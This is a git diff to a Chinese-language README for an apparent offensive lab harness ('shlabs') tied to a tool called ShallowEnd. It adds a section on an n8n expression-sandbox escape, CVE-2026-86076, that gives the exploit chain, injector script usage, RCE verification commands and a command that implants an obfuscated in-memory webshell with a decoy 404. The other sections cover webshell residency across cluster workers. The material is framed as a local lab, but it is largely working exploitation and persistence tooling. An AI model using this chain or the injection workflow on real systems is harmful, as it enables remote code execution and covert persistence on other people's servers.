@@ -314,7 +314,39 @@ profile 错配报 bad decrypt）。
 已实测（2026-11-02）：secure 主靶 rc4 壳 → `SHALLOWEND_EMIT_OK:1` → webshell_test
 连接成功（64ms）→ command_execute exit 0；legacy-open 变体免凭据全通。
 
-## 8. 常见问题
+## 8. base/CVE-2026-86076 — n8n 表达式沙箱逃逸 RCE（真实目标：n8n 1.122.4）
+
+| 项 | 值 |
+|----|-----|
+| 漏洞 | CVE-2026-86076（GHSA-hw8v-xxg5-vvvx，CVSS v3.1 8.8）：表达式编译器 `PrototypeSanitizer` 把计算成员访问改写为 `obj[this.__sanitize(key)]`（sanitizer 经**动态作用域 `this`** 解析），类字段名 `__sanitize` 在字段初始化器（this=实例）遮蔽真 sanitizer → 动态 `constructor` 双跳 → 宿主 `Function` 构造器 → 主进程任意 JS |
+| 目标 | [n8n](https://github.com/n8n-io/n8n)（208k★ 工作流自动化平台，Sustainable Use License，**官方 Docker 镜像** `n8nio/n8n:1.122.4`，monorepo ref `n8n@1.122.4`；修复线 1.123.76/2.37.7/2.38.2） |
+| 形态 | 1.122.x 无 vm 表达式引擎——表达式永远在主进程 legacy 求值（= 宿主进程），零配置即达宿主 RCE；owner 认证（凭据固化在环境，注入器自动注册），workflow 编辑者即满足漏洞前提 |
+| 拓扑 | 单服务 127.0.0.1:21509（容器内 5678）；Express 底座，阶段②③与 velocityjs/Node-RED 靶场同构 |
+| 注入器 | `injectors/cve-2026-86076_n8n.py`（stdlib-only：owner 登录 → 建 manualTrigger+Set workflow（表达式 = 类字段载荷 + `eval(Buffer.from(b64壳))`）→ 手动触发 → 读安装标记 → decoy 404 驻留确认；✅ 已落地验收） |
+
+```bash
+./shlabs.sh up CVE-2026-86076
+curl -s http://127.0.0.1:21509/healthz    # {"ok":true}
+
+# 触发验证（三模式：无害 42 / 拦截指纹 / execSync('id') 上限）
+python3.13 tmp/cve-2026-86076/labs-verify.py --mode benign    # → 42
+python3.13 tmp/cve-2026-86076/labs-verify.py --mode blocked   # → "Expression contains invalid constructor function call"
+python3.13 tmp/cve-2026-86076/labs-verify.py --mode id        # → uid=1000(node)
+
+./shlabs.sh inject CVE-2026-86076 \
+  --loader ~/Library/Caches/ShallowEnd/generated/emit-0203-rc4.js \
+  --action-hash 6422a0fb181a1d2c6b524a0fed6d73728125249b
+# 预期：版本门 OK（n8n@1.122.4）→ 自动注册/登录 owner → Install: SHALLOWEND_EMIT_OK:7
+# → Inject OK — memory shell resident (obfuscated decoy 404 confirmed)
+# 随后 ShallowEnd webshell_test 实连（profile 与壳配对，见环境 README）
+```
+
+**注意**：
+- 注入器含自动 owner 注册（新实例幂等）；凭据 `shlabs@86076.lab` / `Shlabs86076!` 固化在环境 README 与注入器默认值。
+- 2.38.x 默认 vm 引擎下同类字段逃逸只到 isolate 内部（`return 6*7` 可达、`process.mainModule` 不可达），加 `N8N_EXPRESSION_ENGINE=legacy` 才到宿主——引擎边界已容器级实测（vm/legacy 对照），主靶选 1.122.4 无此分歧。
+- 注入的 workflow 会写 `/home/node/.n8n` 卷（执行历史）；`clean` 清卷重置。
+
+## 9. 常见问题
 
 | 症状 | 处置 |
 |------|------|
@@ -326,7 +358,7 @@ profile 错配报 bad decrypt）。
 | 注入成功但 ShallowEnd 连不上 | 内存马驻留在**进程**里；容器重启/`down` 后需重新注入。多进程容器（cluster 模式）见 §6.1：一次注入只感染一个 worker，LB 落点未感染时实连/下发失败重试属预期（EnsureReady 消化）；重复注入换新连接可覆盖全部 worker |
 | flight 重注入返回 200 空响应 | 结构性限制：exploit 请求自带 Next-Action 触发头，驻留壳拦截该头的一切请求——先 `clean` / `down -v` 重建容器再注入 |
 
-## 9. Mem Pipe 交互终端 e2e（主仓）
+## 10. Mem Pipe 交互终端 e2e（主仓）
 
 ShallowEnd 主仓有两个 pipe e2e 用例（`PIPE_E2E=1 go test -tags e2e ./internal/app/ -run <name>`），
 按目标侧 profile 自适应，互斥跳过：
@@ -344,7 +376,7 @@ Dockerfile 变化的镜像）。
 主仓 payload 模板改动生效必须重新 `inject`（容器重启或 `clean && up` 后再注入）；
 同一存活 payload 上重复跑 e2e 需主仓侧 seq 分配器播种晚于上次运行（2026-10-10 起已墙时钟播种）。
 
-## 10. 验收口径
+## 11. 验收口径
 
 每个环境的最小验收 = `./shlabs.sh up <env>` 服务健康 + `./shlabs.sh inject <env>`
 返回注入成功标记（`SSTI_SHELL_OK:<pid>` / flight `exploit ok!`）。
